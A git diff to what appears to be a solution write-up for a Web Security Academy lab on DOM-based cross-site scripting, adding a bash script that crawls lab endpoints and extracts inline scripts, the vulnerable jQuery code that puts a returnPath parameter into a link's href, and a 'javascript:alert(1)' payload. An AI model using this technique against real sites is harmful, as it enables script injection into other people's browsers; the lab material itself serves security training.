@@ -187,13 +187,30 @@ viewed.***
 
 - Solution
 
-    1. Use a crawler to get endpoints.
+    1. Find vulnerable code using this script.
         ```sh
-        echo "https://uuid.web-security-academy.net/" | hakrawler
+        #!/bin/bash
+
+        domains=$(echo "https://uuid.web-security-academy.net/" | hakrawler)
+
+        for domain in $domains
+        do
+            echo "$domain"
+            curl -s "$domain" | sed -n '/<script>/,/<\/script>/p'
+        done
         ```
-    2. 
-        ```sh
-        curl "https://uuid.web-security-academy.net/feedback?returnPath=/" | sed -n '/<script>/,/<\/script>/p'
+    2. Exploit this.
+        ```html
+        https://0a6b003104fc980e82270b7300c00057.web-security-academy.net/feedback?returnPath=/feedback
+        <script>
+            $(function() {
+                $('#backLink').attr("href", (new URLSearchParams(window.location.search)).get('returnPath'));
+            });
+        </script>
+        ```
+    3. Payload.
+        ```html
+        /feedback?returnPath=javascript:alert(1)
         ```
 
 </details>
